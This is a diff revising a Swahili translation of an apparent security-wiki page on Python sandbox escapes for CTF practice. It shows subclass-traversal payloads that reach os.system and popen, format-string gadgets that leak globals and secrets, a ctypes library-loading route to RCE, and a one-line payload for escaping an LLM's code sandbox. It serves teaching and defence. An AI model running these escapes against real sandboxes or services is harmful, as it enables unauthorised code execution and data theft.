+Hapa ninataka kueleza jinsi ya kutambua kwa urahisi **utendaji hatari zaidi uliopakiwa** na kupendekeza mbinu za unyonyaji zinazotegemeka zaidi.
 
-#### Kufikia subclasses kwa kutumia bypasses
+#### <span class="translation-source-anchor" id="accessing-subclasses-with-bypasses"></span>Kufikia subclasses kwa kutumia njia za kukwepa
 
-Mojawapo ya sehemu nyeti zaidi za technique hii ni kuweza **kufikia base subclasses**. Katika mifano iliyotangulia, hili lilifanywa kwa kutumia `''.__class__.__base__.__subclasses__()` lakini kuna **njia nyingine zinazowezekana**:
+Mojawapo ya sehemu nyeti zaidi za mbinu hii ni kuweza **kufikia subclasses za msingi**. Katika mifano iliyotangulia hili lilifanywa kwa kutumia `''.__class__.__base__.__subclasses__()`, lakini kuna **njia nyingine zinazowezekana**:
 
 ```python
 #You can access the base from mostly anywhere (in regular conditions)
@@ -583,9 +583,9 @@ defined_func.__class__.__base__.__subclasses__()
 (''|attr('\x5f\x5fclass\x5f\x5f')|attr('\x5f\x5fmro\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')(1)|attr('\x5f\x5fsubclasses\x5f\x5f')()|attr('\x5f\x5fgetitem\x5f\x5f')(132)|attr('\x5f\x5finit\x5f\x5f')|attr('\x5f\x5fglobals\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('popen'))('cat+flag.txt').read()
 ```
 
-### Kupata maktaba hatari zilizopakiwa
+### <span class="translation-source-anchor" id="finding-dangerous-libraries-loaded"></span>Kutafuta maktaba hatari zilizopakiwa
 
-Kwa mfano, ukijua kwamba kwa kutumia maktaba **`sys`** inawezekana **ku-import maktaba yoyote**, unaweza kutafuta **modules zote zilizopakiwa ambazo zime-import sys ndani yake**:
+Kwa mfano, ukijua kuwa maktaba ya **`sys`** huwezesha **kuingiza maktaba zozote**, unaweza kutafuta **moduli zote zilizopakiwa ambazo zimeingiza sys ndani yake**:
 
 ```python
 [ x.__name__ for x in ''.__class__.__base__.__subclasses__() if "wrapper" not in str(x.__init__) and "sys" in x.__init__.__globals__ ]
@@ -598,7 +598,7 @@ Kuna nyingi, na **tunahitaji moja tu** kutekeleza amri:
 [ x.__init__.__globals__ for x in ''.__class__.__base__.__subclasses__() if "wrapper" not in str(x.__init__) and "sys" in x.__init__.__globals__ ][0]["sys"].modules["os"].system("ls")
 ```
 
-Tunaweza kufanya jambo hilohilo kwa kutumia **maktaba nyingine** tunazojua zinaweza kutumika **kuendesha amri**:
+Tunaweza kufanya vivyo hivyo na **maktaba nyingine** tunazojua zinaweza kutumiwa **kutekeleza amri**:
 
 ```python
 #os
@@ -634,7 +634,7 @@ Tunaweza kufanya jambo hilohilo kwa kutumia **maktaba nyingine** tunazojua zinaw
 [ x.__init__.__globals__ for x in ''.__class__.__base__.__subclasses__() if "wrapper" not in str(x.__init__) and "pdb" in x.__init__.__globals__ ][0]["pdb"].os.system("ls")
 ```
 
-Zaidi ya hayo, tunaweza hata kutafuta modules zipi zinazopakia libraries hasidi:
+Zaidi ya hayo, tunaweza hata kutafuta moduli zinazopakia maktaba hasidi:
 
 ```python
 bad_libraries_names = ["os", "commands", "subprocess", "pty", "importlib", "imp", "sys", "builtins", "pip", "pdb"]
@@ -655,7 +655,7 @@ pdb:
 """
 ```
 
-Zaidi ya hayo, ikiwa unafikiri **maktaba nyingine** zinaweza **kuita functions ili kutekeleza amri**, tunaweza pia **kuchuja kwa majina ya functions** ndani ya maktaba zinazowezekana:
+Zaidi ya hayo, ikiwa unadhani **maktaba nyingine** zinaweza **kuomba vitendaji vya kutekeleza amri**, tunaweza pia **kuchuja kwa majina ya vitendaji** ndani ya maktaba zinazowezekana:
 
 ```python
 bad_libraries_names = ["os", "commands", "subprocess", "pty", "importlib", "imp", "sys", "builtins", "pip", "pdb"]
@@ -690,10 +690,10 @@ __builtins__: _ModuleLock, _DummyModuleLock, _ModuleLockManager, ModuleSpec, Fil
 """
 ```
 
-## Utafutaji wa Kujirudia wa Builtins, Globals...
+## <span class="translation-source-anchor" id="recursive-search-of-builtins-globals"></span>Utafutaji Rekursivu wa Builtins, Globals...
 
 > [!WARNING]
-> Hii ni **nzuri sana**. Ikiwa **unatafuta object kama globals, builtins, open au chochote**, tumia tu script hii ili **kutafuta kwa kujirudia maeneo unayoweza kupata object hiyo.**
+> Hili ni **bora sana**. Ikiwa **unatafuta kitu kama globals, builtins, open au chochote** , tumia tu hati hii **kutafuta kwa kurudia mahali unapoweza kupata kitu hicho.**
 
 ```python
 import os, sys # Import these to find more gadgets
@@ -811,16 +811,16 @@ if __name__ == "__main__":
     main()
 ```
 
-Unaweza kuangalia matokeo ya script hii kwenye ukurasa huu:
+Unaweza kuangalia matokeo ya hati hii kwenye ukurasa huu:
 
 
 {{#ref}}
 https://github.com/carlospolop/hacktricks/blob/master/generic-methodologies-and-resources/python/bypass-python-sandboxes/broken-reference/README.md
 {{#endref}}
 
-## Python Format String
+## <span class="translation-source-anchor" id="python-format-string"></span>Mfuatano wa Umbizo la Python
 
-Uki **tuma** **string** kwa Python itakayofanyiwa **format**, unaweza kutumia `{}` kufikia **taarifa za ndani za Python.** Kwa mfano, unaweza kutumia mifano iliyotangulia kufikia globals au builtins.<sup>[[14]](#references)</sup>
+Ukituma **mfuatano** **wa herufi** kwa Python ambao uta**umbizwa**, unaweza kutumia `{}` kufikia **taarifa za ndani za Python.** Unaweza kutumia mifano iliyotangulia kufikia globals au builtins, kwa mfano.<sup>[[14]](#references)</sup>
 
 ```python
 # Example from https://www.geeksforgeeks.org/vulnerability-in-str-format-in-python/
@@ -842,18 +842,18 @@ st = "{people_obj.__init__.__globals__[CONFIG][KEY]}"
 get_name_for_avatar(st, people_obj = people)
 ```
 
-Zingatia kwamba unaweza **kupata attributes** kwa njia ya kawaida ukitumia **nukta** kama `people_obj.__init__` na **kipengele cha dict** kwa kutumia **mabano** bila alama za kunukuu `__globals__[CONFIG]`
+Kumbuka jinsi unavyoweza **kufikia sifa** kwa njia ya kawaida kwa kutumia **nukta** kama `people_obj.__init__` na **kipengele cha dict** kwa kutumia **mabano** bila alama za kunukuu `__globals__[CONFIG]`
 
-Pia zingatia kwamba unaweza kutumia `.__dict__` kuorodhesha vipengele vya object `get_name_for_avatar("{people_obj.__init__.__globals__[os].__dict__}", people_obj = people)`
+Pia kumbuka kwamba unaweza kutumia `.__dict__` kuorodhesha vipengele vya kitu `get_name_for_avatar("{people_obj.__init__.__globals__[os].__dict__}", people_obj = people)`
 
-Sifa nyingine za kuvutia za format strings ni uwezekano wa **kutekeleza** **functions** **`str`**, **`repr`** na **`ascii`** kwenye object iliyoonyeshwa kwa kuongeza **`!s`**, **`!r`**, **`!a`** mtawalia:
+Sifa nyingine za kuvutia za mifuatano ya umbizo ni uwezekano wa **kutekeleza** **vitendaji** **`str`**, **`repr`** na **`ascii`** kwa kitu kilichoonyeshwa kwa kuongeza **`!s`**, **`!r`**, **`!a`** mtawalia:
 
 ```python
 st = "{people_obj.__init__.__globals__[CONFIG][KEY]!a}"
 get_name_for_avatar(st, people_obj = people)
 ```
 
-Aidha, inawezekana **kuandika formatters mpya** ndani ya classes:
+Zaidi ya hayo, inawezekana **kuandika vumbuzi vipya vya umbizo** katika madarasa:
 
 ```python
 class HAL9000(object):
@@ -866,17 +866,17 @@ class HAL9000(object):
 #I'm afraid I can't do that.
 ```
 
-**Mifano zaidi** kuhusu mifano ya **format** **string** inaweza kupatikana kwenye [**https://pyformat.info/**](https://pyformat.info)
+**Mifano zaidi** kuhusu **mifano** ya **mifuatano** ya umbizo inaweza kupatikana katika [**https://pyformat.info/**](https://pyformat.info)
 
 > [!CAUTION]
-> Angalia pia ukurasa ufuatao kwa gadgets zitakaz**osoma taarifa nyeti kutoka kwa objects za ndani za Python**:
+> Pia angalia ukurasa ufuatao kwa vifaa vinavyoweza r**kusoma taarifa nyeti kutoka kwa vitu vya ndani vya Python**:
 
 
 {{#ref}}
 ../python-internal-read-gadgets.md
 {{#endref}}
 
-### Payloads za Ufichuaji wa Taarifa Nyeti
+### <span class="translation-source-anchor" id="sensitive-information-disclosure-payloads"></span>Mizigo ya Kufichua Taarifa Nyeti
 
 ```python
 {whoami.__class__.__dict__}
@@ -894,22 +894,22 @@ x = new_user.User(username='{i.find.__globals__[so].mapperlib.sys.modules[__main
 str(x) # Out: clueless
 ```
 
-### LLM Jails bypass
+### <span class="translation-source-anchor" id="llm-jails-bypass"></span>Kukwepa vizuizi vya LLM
 
 Kutoka [hapa](https://www.cyberark.com/resources/threat-research-blog/anatomy-of-an-llm-rce): `().class.base.subclasses()[108].load_module('os').system('dir')`.<sup>[[12]](#references)</sup>
 
-### Kutoka format hadi RCE kwa kupakia libraries
+### <span class="translation-source-anchor" id="from-format-to-rce-loading-libraries"></span>Kutoka umbizo hadi RCE kwa kupakia maktaba
 
-Kulingana na [**TypeMonkey chall kutoka kwenye writeup hii**](https://corgi.rip/posts/buckeye-writeups/) inawezekana kupakia libraries zozote kutoka kwenye diski kwa kutumia vibaya udhaifu wa format string katika python.<sup>[[13]](#references)</sup>
+Kulingana na [**changamoto ya TypeMonkey kutoka kwenye maelezo haya**](https://corgi.rip/posts/buckeye-writeups/), inawezekana kupakia maktaba yoyote kutoka kwenye diski kwa kutumia vibaya udhaifu wa mfuatano wa umbizo katika Python.<sup>[[13]](#references)</sup>
 
-Kama ukumbusho, kila wakati kitendo kinapofanywa katika python, function fulani hutekelezwa. Kwa mfano, `2*3` itatekeleza **`(2).mul(3)`** au **`{'a':'b'}['a']`** itakuwa **`{'a':'b'}.__getitem__('a')`**.
+Kama ukumbusho, kila mara kitendo kinapofanywa katika Python, kitendaji fulani hutekelezwa. Kwa mfano, `2*3` itatekeleza **`(2).mul(3)`** au **`{'a':'b'}['a']`** itakuwa **`{'a':'b'}.__getitem__('a')`**.
 
-Una mifano zaidi kama hii katika sehemu ya [**Python execution without calls**](#python-execution-without-calls).
+Mifano mingine kama hii inapatikana katika sehemu ya [**Utekelezaji wa Python bila miito**](#python-execution-without-calls).
 
-Udhaifu wa format string katika python hauruhusu kutekeleza function (hauruhusu kutumia mabano ya duara), kwa hivyo haiwezekani kupata RCE kama `'{0.system("/bin/sh")}'.format(os)`.\
-Hata hivyo, inawezekana kutumia `[]`. Kwa hiyo, ikiwa library ya kawaida ya python ina method ya **`__getitem__`** au **`__getattr__`** inayotekeleza code yoyote, inawezekana kuitumia vibaya kupata RCE.
+Udhaifu wa mfuatano wa umbizo la Python hauruhusu kutekeleza kitendaji (hauruhusu kutumia mabano), kwa hiyo haiwezekani kupata RCE kama `'{0.system("/bin/sh")}'.format(os)`.\
+Hata hivyo, inawezekana kutumia `[]`. Kwa hiyo, ikiwa maktaba ya kawaida ya Python ina mbinu ya **`__getitem__`** au **`__getattr__`** inayotekeleza msimbo wowote, inawezekana kuitumia vibaya kupata RCE.
 
-Ikitafutwa gadget kama hiyo katika python, writeup inapendekeza [**Github search query**](https://github.com/search?q=repo%3Apython%2Fcpython+%2Fdef+%28__getitem__%7C__getattr__%29%2F+path%3ALib%2F+-path%3ALib%2Ftest%2F&type=code). Humo alipata [hii](https://github.com/python/cpython/blob/43303e362e3a7e2d96747d881021a14c7f7e3d0b/Lib/ctypes/__init__.py#L463):
+Katika kutafuta kifaa kama hicho katika Python, maelezo haya yanapendekeza [**swali hili la utafutaji la GitHub**](https://github.com/search?q=repo%3Apython%2Fcpython+%2Fdef+%28__getitem__%7C__getattr__%29%2F+path%3ALib%2F+-path%3ALib%2Ftest%2F&type=code). Hapo ndipo alipopata [hiki](https://github.com/python/cpython/blob/43303e362e3a7e2d96747d881021a14c7f7e3d0b/Lib/ctypes/__init__.py#L463):
 
 ```python
 class LibraryLoader(object):
@@ -933,22 +933,22 @@ cdll = LibraryLoader(CDLL)
 pydll = LibraryLoader(PyDLL)
 ```
 
-Gadget hii inaruhusu **kupakia maktaba kutoka kwenye diski**. Kwa hiyo, inahitajika kwa namna fulani **kuandika au kupakia maktaba ya kupakiwa** ikiwa imekusanywa kwa usahihi kwenye seva inayoshambuliwa.
+Kifaa hiki hukuruhusu **kupakia maktaba kutoka kwenye diski**. Kwa hivyo, inahitajika kwa namna fulani **kuandika au kupakia maktaba itakayopakiwa** ikiwa imekusanywa kwa usahihi kwenye seva inayoshambuliwa.
 
 ```python
 '{i.find.__globals__[so].mapperlib.sys.modules[ctypes].cdll[/path/to/file]}'
 ```
 
-Changamoto hii kwa kweli hutumia vulnerability nyingine kwenye server inayoruhusu kuunda files zozote kwenye diski ya server.
+Changamoto hii kwa hakika hutumia vibaya udhaifu mwingine kwenye seva unaoruhusu kuunda faili zozote kwenye diski ya seva.
 
-## Kuchambua Python Objects
+## <span class="translation-source-anchor" id="dissecting-python-objects"></span>Kuchunguza Vipengee vya Python
 
 > [!TIP]
-> Ikiwa unataka **kujifunza** kwa kina kuhusu **python bytecode**, soma chapisho hili **zuri sana** kuhusu mada hii: [**https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d**](https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d)
+> Ikiwa ungependa **kujifunza** kwa kina kuhusu **bytecode ya Python** , soma chapisho hili **zuri sana** kuhusu mada hii: [**https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d**](https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d)
 
-Katika baadhi ya CTFs, unaweza kupewa jina la **custom function iliyo na flag** na unahitaji kuchunguza **ndani** ya **function** ili kuitoa.
+Katika baadhi ya CTF, unaweza kupewa jina la **kitendakazi maalum ambamo bendera imehifadhiwa** , na utahitaji kuchunguza **undani** wa **kitendakazi** ili kuitoa.
 
-Hii ndiyo function ya kuchunguza:
+Hiki ndicho kitendakazi cha kukichunguza:
 
 ```python
 def get_flag(some_input):
@@ -961,7 +961,7 @@ def get_flag(some_input):
         return "Nope"
 ```
 
-#### dir
+#### <span class="translation-source-anchor" id="dir"></span>saraka
 
 ```python
 dir() #General dir() to find what we have loaded
@@ -970,9 +970,9 @@ dir(get_flag) #Get info tof the function
 ['__call__', '__class__', '__closure__', '__code__', '__defaults__', '__delattr__', '__dict__', '__doc__', '__format__', '__get__', '__getattribute__', '__globals__', '__hash__', '__init__', '__module__', '__name__', '__new__', '__reduce__', '__reduce_ex__', '__repr__', '__setattr__', '__sizeof__', '__str__', '__subclasshook__', 'func_closure', 'func_code', 'func_defaults', 'func_dict', 'func_doc', 'func_globals', 'func_name']
 ```
 
-#### globals
+#### <span class="translation-source-anchor" id="globals"></span>vigeu vya kimataifa
 
-`__globals__` and `func_globals`(Sawa) Hupata mazingira ya kimataifa. Katika mfano, unaweza kuona baadhi ya modules zilizoingizwa, baadhi ya variables za kimataifa na maudhui yake yaliyotangazwa:
+`__globals__` na `func_globals`(Vilevile) Hupata mazingira ya kimataifa. Katika mfano huu unaweza kuona baadhi ya moduli zilizoingizwa, baadhi ya vigeu vya kimataifa na maudhui yake yaliyotangazwa:
 
 ```python
 get_flag.func_globals
@@ -983,11 +983,11 @@ get_flag.__globals__
 CustomClassObject.__class__.__init__.__globals__
 ```
 
-[**Tazama hapa maeneo mengine ya kupata globals**](#globals-and-locals)
+[**Angalia hapa sehemu nyingine za kupata vigeu vya kimataifa**](#globals-and-locals)
 
-### **Kufikia code ya function**
+### <span class="translation-source-anchor" id="accessing-the-function-code"></span>**Kufikia msimbo wa kitendakazi**
 
-**`__code__`** na `func_code`: Unaweza **kufikia** **attribute** hii ya function ili **kupata code object** ya function.
+**`__code__`** na `func_code`: Unaweza **kufikia** **sifa** hii ya kitendakazi ili **kupata kipengee cha msimbo** cha kitendakazi.
 
 ```python
 # In our current example
@@ -1003,7 +1003,7 @@ dir(get_flag.__code__)
 ['__class__', '__cmp__', '__delattr__', '__doc__', '__eq__', '__format__', '__ge__', '__getattribute__', '__gt__', '__hash__', '__init__', '__le__', '__lt__', '__ne__', '__new__', '__reduce__', '__reduce_ex__', '__repr__', '__setattr__', '__sizeof__', '__str__', '__subclasshook__', 'co_argcount', 'co_cellvars', 'co_code', 'co_consts', 'co_filename', 'co_firstlineno', 'co_flags', 'co_freevars', 'co_lnotab', 'co_name', 'co_names', 'co_nlocals', 'co_stacksize', 'co_varnames']
 ```
 
-### Kupata Taarifa za Msimbo
+### <span class="translation-source-anchor" id="getting-code-information"></span>Kupata Taarifa za Msimbo
 
 ```python
 # Another example
@@ -1051,7 +1051,7 @@ get_flag.__code__.co_code
 'd\x01\x00}\x01\x00d\x02\x00}\x02\x00d\x03\x00d\x04\x00g\x02\x00}\x03\x00|\x00\x00|\x02\x00k\x02\x00r(\x00d\x05\x00Sd\x06\x00Sd\x00\x00S'
 ```
 
-### **Kutenganisha function**
+### <span class="translation-source-anchor" id="disassembly-a-function"></span>**Kutenganisha msimbo wa kitendakazi**
 
 ```python
 import dis
@@ -1081,7 +1081,7 @@ dis.dis(get_flag)
              47 RETURN_VALUE
 ```
 
-Kumbuka kwamba **ikiwa huwezi ku-import `dis` ndani ya python sandbox** unaweza kupata **bytecode** ya function (`get_flag.func_code.co_code`) na kuifanyia **disassemble** kwenye kompyuta yako. Hutaona yaliyomo kwenye variables zinazopakiwa (`LOAD_CONST`), lakini unaweza kuyakisia kutokana na (`get_flag.func_code.co_consts`) kwa sababu `LOAD_CONST` pia huonyesha offset ya variable inayopakiwa.
+Kumbuka kwamba **ikiwa huwezi kuingiza `dis` kwenye sandbox ya Python** , unaweza kupata **bytecode** ya kitendakazi (`get_flag.func_code.co_code`) na **kuutenganisha** kwenye kompyuta yako. Hutaona maudhui ya vigeu vinavyopakiwa (`LOAD_CONST`), lakini unaweza kuyakisia kutoka kwa (`get_flag.func_code.co_consts`) kwa sababu `LOAD_CONST`pia huonyesha nafasi ya kigeu kinachopakiwa.
 
 ```python
 dis.dis('d\x01\x00}\x01\x00d\x02\x00}\x02\x00d\x03\x00d\x04\x00g\x02\x00}\x03\x00|\x00\x00|\x02\x00k\x02\x00r(\x00d\x05\x00Sd\x06\x00Sd\x00\x00S')
@@ -1105,10 +1105,10 @@ dis.dis('d\x01\x00}\x01\x00d\x02\x00}\x02\x00d\x03\x00d\x04\x00g\x02\x00}\x03\x0
          47 RETURN_VALUE
 ```
 
-## Kukompile Python
+## <span class="translation-source-anchor" id="compiling-python"></span>Kukusanya Python
 
-Sasa, hebu tufikirie kwamba kwa namna fulani unaweza **kutoa taarifa kuhusu function ambayo huwezi kui-execute** lakini **unahitaji** **kui-execute**.\
-Kama ilivyo kwenye mfano ufuatao, **unaweza kufikia code object** ya function hiyo, lakini kwa kusoma tu disassemble **hujui jinsi ya kukokotoa flag** (_fikiria function changamano zaidi ya `calc_flag`_).<sup>[[3]](#references)</sup>
+Sasa, hebu tuseme kwamba kwa namna fulani unaweza **kutupa taarifa kuhusu kitendakazi ambacho huwezi kutekeleza** , lakini **unahitaji** **kukitekeleza** .\
+Kama ilivyo kwenye mfano ufuatao, **unaweza kufikia kipengee cha msimbo** cha kitendakazi hicho, lakini kwa kusoma tu msimbo uliotenganishwa **hujui jinsi ya kukokotoa bendera** (_wazia kitendakazi changamani zaidi cha `calc_flag`_).<sup>[[3]](#references)</sup>
 
 ```python
 def get_flag(some_input):
@@ -1123,9 +1123,9 @@ def get_flag(some_input):
         return "Nope"
 ```
 
-### Kuunda code object
+### <span class="translation-source-anchor" id="creating-the-code-object"></span>Kuunda kipengee cha msimbo
 
-Kwanza kabisa, tunahitaji kujua **jinsi ya kuunda na kutekeleza code object** ili tuweze kuunda moja ya kutekeleza function yetu iliyoleak:
+Kwanza kabisa, tunahitaji kujua **jinsi ya kuunda na kutekeleza kipengee cha msimbo** ili tuweze kuunda kimoja cha kutekeleza kitendakazi chetu kilichovujishwa:
 
 ```python
 code_type = type((lambda: None).__code__)
@@ -1147,7 +1147,7 @@ function_type(code_obj, mydict, None, None, None)("secretcode")
 ```
 
 > [!TIP]
-> Kulingana na toleo la python, **vigezo** vya `code_type` vinaweza kuwa na **mpangilio tofauti**. Njia bora ya kujua mpangilio wa vigezo katika toleo la python unalotumia ni kuendesha:
+> Kulingana na toleo la Python, **vigezo** vya `code_type` vinaweza kuwa na **mpangilio tofauti**. Njia bora ya kujua mpangilio wa vigezo katika toleo la Python unalotumia ni kuendesha:
 >
 > ```
 > import types
@@ -1155,10 +1155,10 @@ function_type(code_obj, mydict, None, None, None)("secretcode")
 > 'code(argcount, posonlyargcount, kwonlyargcount, nlocals, stacksize,\n      flags, codestring, constants, names, varnames, filename, name,\n      firstlineno, lnotab[, freevars[, cellvars]])\n\nCreate a code object.  Not for the faint of heart.'
 > ```
 
-### Kuunda upya function iliyoleak
+### <span class="translation-source-anchor" id="recreating-a-leaked-function"></span>Kuunda upya kitendakazi kilichovujishwa
 
 > [!WARNING]
-> Katika mfano ufuatao, tutachukua data yote inayohitajika ili kuunda upya function moja kwa moja kutoka kwa code object ya function hiyo. Katika **mfano halisi**, **values** zote za kutekeleza function **`code_type`** ndizo utahitaji ku-leak.
+> Katika mfano ufuatao, tutachukua moja kwa moja kutoka kwenye kipengee cha msimbo wa kitendakazi data yote inayohitajika ili kukiunda upya. Katika **mfano halisi**, **utahitaji kuvuja** **thamani** zote za kutekeleza chaguo la kukokotoa **`code_type`** .
 
 ```python
 fc = get_flag.__code__
@@ -1171,12 +1171,12 @@ function_type(code_obj, mydict, None, None, None)("secretcode")
 #ThisIsTheFlag
 ```
 
-### Kukwepa Ulinzi
+### <span class="translation-source-anchor" id="bypass-defenses"></span>Kukwepa Ulinzi
 
-Katika mifano iliyotangulia mwanzoni mwa chapisho hili, unaweza kuona **jinsi ya kutekeleza msimbo wowote wa python kwa kutumia function ya `compile`**. Hili linavutia kwa sababu unaweza **kutekeleza script nzima** zenye loops na kila kitu kwa **one liner** (na tunaweza kufanya vivyo hivyo kwa kutumia **`exec`**).\
-Hata hivyo, wakati mwingine inaweza kuwa muhimu **kuunda** **compiled object** kwenye mashine ya ndani na kuitekeleza kwenye **mashine ya CTF** (kwa mfano kwa sababu hatuna function ya `compiled` kwenye CTF).
+Katika mifano iliyotangulia mwanzoni mwa chapisho hili, unaweza kuona **jinsi ya kutekeleza msimbo wowote wa Python kwa kutumia chaguo la kukokotoa `compile`**. Hili linavutia kwa sababu unaweza **kutekeleza hati nzima** zenye vitanzi na kila kitu ndani ya **mstari mmoja** (na tunaweza kufanya vivyo hivyo kwa kutumia **`exec`**).\
+Hata hivyo, wakati mwingine inaweza kuwa muhimu **kuunda** **kitu kilichokompailiwa** kwenye mashine ya ndani na kukitekeleza kwenye **mashine ya CTF** (kwa mfano, kwa sababu hatuna chaguo la kukokotoa `compiled` kwenye CTF).
 
-Kwa mfano, tukompile na kutekeleza kwa mikono function inayosoma _./poc.py_:
+Kwa mfano, tukompaili na kutekeleza wenyewe chaguo la kukokotoa linalosoma _./poc.py_:
 
 ```python
 #Locally
@@ -1205,7 +1205,7 @@ codeobj = code_type(0, 0, 3, 64, bytecode, consts, names, (), 'noname', '<module
 function_type(codeobj, mydict, None, None, None)()
 ```
 
-Ikiwa huwezi kufikia `eval` au `exec`, unaweza kuunda **function halisi**, lakini kuiita moja kwa moja kwa kawaida kutashindikana kwa sababu ya: _constructor not accessible in restricted mode_. Kwa hiyo unahitaji **function isiyo katika mazingira yenye vizuizi ili kuita function hii.**
+Ikiwa huwezi kufikia `eval` au `exec`, unaweza kuunda **chaguo la kukokotoa linalofaa**, lakini kuliita moja kwa moja kwa kawaida kutashindwa kwa ujumbe huu: _constructor haipatikani katika hali yenye vizuizi_. Kwa hiyo unahitaji **chaguo la kukokotoa ambalo halipo katika mazingira yenye vizuizi ili liite chaguo hili la kukokotoa.**
 
 ```python
 #Compile a regular print
@@ -1215,23 +1215,23 @@ f = ftype(ctype(1, 1, 1, 67, '|\x00\x00GHd\x00\x00S', (None,), (), ('s',), 'stdi
 f(42)
 ```
 
-## Kutenganisha Python Iliyokompailiwa
+## <span class="translation-source-anchor" id="decompiling-compiled-python"></span>Kutengua Kompilesheni ya Python Iliyokompailiwa
 
-Kwa kutumia zana kama [**https://www.decompiler.com/**](https://www.decompiler.com), mtu anaweza **decompile** code ya Python iliyokompailiwa.
+Kwa kutumia zana kama [**https://www.decompiler.com/**](https://www.decompiler.com), mtu anaweza **kutengua kompilesheni** ya msimbo wa Python uliokompailiwa.
 
-**Angalia mafunzo haya**:
+**Tazama mafunzo haya**:
 
 
 {{#ref}}
 ../../basic-forensic-methodology/specific-software-file-type-tricks/.pyc.md
 {{#endref}}
 
-## Python Nyinginezo
+## <span class="translation-source-anchor" id="misc-python"></span>Mambo Mengine ya Python
 
-### Assert
+### <span class="translation-source-anchor" id="assert"></span>Thibitisha
 
-Python inapoendeshwa ikiwa na optimizations na param `-O`, itaondoa kauli za assert na code yoyote inayotegemea thamani ya **debug**.\
-Kwa hivyo, ukaguzi kama huu:<sup>[[6]](#references)</sup>
+Python inapotekelezwa ikiwa na uboreshaji kwa kutumia kigezo `-O`, kauli za assert na msimbo wowote unaotegemea thamani ya **debug** huondolewa.\
+Kwa hiyo, ukaguzi kama ufuatao:<sup>[[6]](#references)</sup>
 
 ```python
 def check_permission(super_user):
@@ -1242,28 +1242,28 @@ def check_permission(super_user):
         print(f"\nNot a Super User!!!\n")
 ```
 
-itakwepukwa
+utakwepwa
 
 ## <span class="translation-source-anchor" id="references"></span>Marejeleo
 
 - [1] [Pyjail](https://lbarman.ch/blog/pyjail/)
-- [2] [Kutoroka Sandbox ya Python - CTF Wiki](https://ctf-wiki.github.io/ctf-wiki/pwn/linux/sandbox/python-sandbox-escape/)
-- [3] [Kutoroka sandbox ya Python (maelezo ya mashindano ya NdH 2013)](https://blog.delroth.net/2013/03/escaping-a-python-sandbox-ndh-2013-quals-writeup/)
-- [4] [Kutoroka 'sandbox' ya Python](https://gynvael.coldwind.pl/n/python_sandbox_escape)
+- [2] [Kukwepa Sandbox ya Python - CTF Wiki](https://ctf-wiki.github.io/ctf-wiki/pwn/linux/sandbox/python-sandbox-escape/)
+- [3] [Kukwepa sandbox ya Python (maelezo ya mashindano ya kufuzu ya NdH 2013)](https://blog.delroth.net/2013/03/escaping-a-python-sandbox-ndh-2013-quals-writeup/)
+- [4] [Kukwepa 'sandbox' ya Python](https://gynvael.coldwind.pl/n/python_sandbox_escape)
 - [5] [Eval kwa kweli ni hatari](https://nedbatchelder.com/blog/201206/eval_really_is_dangerous.html)
-- [6] [Jinsi Assertions Zinavyoweza Kukufanya Udukiwe](https://infosecwriteups.com/how-assertions-can-get-you-hacked-da22c84fb8f6)
-- [7] [CVE-2023-33733 (RCE ya tathmini ya expression katika ReportLab rl_safe_eval) – NVD](https://nvd.nist.gov/vuln/detail/cve-2023-33733)
-- [8] [c53elyas/CVE-2023-33733 PoC na maelezo](https://github.com/c53elyas/CVE-2023-33733)
-- [9] [0xdf: University (HTB) – Kutumia xhtml2pdf/ReportLab CVE-2023-33733 kupata RCE](https://0xdf.gitlab.io/2025/08/09/htb-university.html)
-- [10] [0xdf: HTB Interpreter – RCE ya Mirth Connect XStream, kuvunja hash za Mirth, na kupandisha mamlaka kupitia Flask f-string eval](https://0xdf.gitlab.io/2026/05/30/htb-interpreter.html)
-- [11] [SECCON CTF 2022 Quals: Maelezo ya waandishi (Kiingereza)](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy)
-- [12] [Anatomia ya LLM RCE - Blogu ya Utafiti wa Vitisho ya CyberArk](https://www.cyberark.com/resources/threat-research-blog/anatomy-of-an-llm-rce)
-- [13] [Maelezo ya waandishi wa BuckeyeCTF 2024](https://corgi.rip/posts/buckeye-writeups/)
-- [14] [GeeksforGeeks – Udhaifu katika str.format() ya Python](https://www.geeksforgeeks.org/vulnerability-in-str-format-in-python/)
-- [15] [ur4ndom – GCTF 2022 Treebox](https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/)
+- [6] [Jinsi Assertions Zinavyoweza Kufanya Udukiwe](https://infosecwriteups.com/how-assertions-can-get-you-hacked-da22c84fb8f6)
+- [7] [CVE-2023-33733 (Tathmini ya usemi wa ReportLab rl_safe_eval na RCE) – NVD](https://nvd.nist.gov/vuln/detail/cve-2023-33733)
+- [8] [c53elyas/CVE-2023-33733 PoC na maelezo ya kiufundi](https://github.com/c53elyas/CVE-2023-33733)
+- [9] [0xdf: University (HTB) – Kutumia udhaifu wa xhtml2pdf/ReportLab CVE-2023-33733 kupata RCE](https://0xdf.gitlab.io/2025/08/09/htb-university.html)
+- [10] [0xdf: HTB Interpreter – RCE ya Mirth Connect XStream, kuvunja hash za Mirth, na kupandisha marupurupu kupitia tathmini ya f-string ya Flask](https://0xdf.gitlab.io/2026/05/30/htb-interpreter.html)
+- [11] [SECCON CTF 2022 Quals: Maandishi ya waandishi (Kiingereza)](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy)
+- [12] [Anatomia ya RCE katika LLM - Blogu ya Utafiti wa Vitisho ya CyberArk](https://www.cyberark.com/resources/threat-research-blog/anatomy-of-an-llm-rce)
+- [13] [Maandishi ya waandishi wa BuckeyeCTF 2024](https://corgi.rip/posts/buckeye-writeups/)
+- [14] [GeeksforGeeks – Athari ya kiusalama katika str.format() ya Python](https://www.geeksforgeeks.org/vulnerability-in-str-format-in-python/)
+- [15] [ur4ndom – GCTF 2022 Kisanduku cha Mti](https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/)
 - [16] [checkoway.net - Tafakari - Pickle](https://checkoway.net/musings/pickle)
-- [17] [Kuvunja AWS MCP Python Sandbox](https://xplo1t-sec.github.io/posts/breaking-the-aws-mcp-python-sandbox/)
-- [18] [PEP 634 - Ulinganishaji wa Miundo: Uainishaji](https://peps.python.org/pep-0634/#class-patterns)
